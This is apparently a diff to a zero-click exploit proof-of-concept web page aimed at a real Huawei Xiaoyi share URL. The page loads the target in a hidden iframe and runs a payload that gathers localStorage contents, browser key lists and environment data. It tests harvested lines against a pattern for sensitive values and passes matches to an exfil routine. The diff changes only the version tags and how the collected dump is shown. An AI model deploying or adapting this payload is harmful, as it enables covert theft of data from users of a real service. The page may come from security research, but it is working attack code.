@@ -13,7 +13,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.4 单页零click</div>
+<div id="ver">POC v4.6 单页零click</div>
 <div id="st">初始化…</div>
 <!-- 隐藏iframe预热：victim响应预取+renderer孵化（原始100%形态核心） -->
 <iframe src="https://xiaoyi.huawei.com/s/ffcc052e8b" style="width:1px;height:1px;opacity:0.05"></iframe>
@@ -38,7 +38,7 @@ var TARGET = 'https://xiaoyi.huawei.com/s/ffcc052e8b';
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.4' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.6' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -78,7 +78,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.4] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.6] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -104,7 +104,7 @@ function WIN_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.4] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.6] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -174,20 +174,24 @@ function WIN_PAYLOAD() {
       R.hwbrowser_keys = ks.join(',').substring(0, 400);
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
-  try { alert('[H-016 P3-WIN v4.4] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
-  setTimeout(function () {
+  R.env = out.substring(0, 1200);
+  function fullDump() {
+    return JSON.stringify(R, null, 1);
+  }
+  function writeDump() {
     try {
-      var dump = JSON.stringify(R, null, 1).substring(0, 1800);
-      try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v4.4] ' + dump);
+      var dump = fullDump();
+      try { localStorage.setItem('p3r', dump.substring(0, 1600)); } catch (e8) { }
+      var safe = dump.replace(/&/g, '&amp;').replace(/</g, '&lt;');
+      document.open();
+      document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
+        '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
+        '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}</style></head><body>' +
+        '<div id="h">[H-016 P3-DUMP v4.6] ' + location.href + '</div>' + safe + '</body></html>');
+      document.close();
     } catch (e) { }
-  }, 1000);
-  setTimeout(function () {
-    try {
-      var dump2 = JSON.stringify(R, null, 1).substring(0, 1800);
-      try { localStorage.setItem('p3r', dump2); } catch (e9) { }
-    } catch (e) { }
-  }, 6000);
+  }
+  setTimeout(writeDump, 6000);
 }
 
 /* 失败分支：遥测+立即同步重发（原始形态：cadence=D≈260-280ms） */
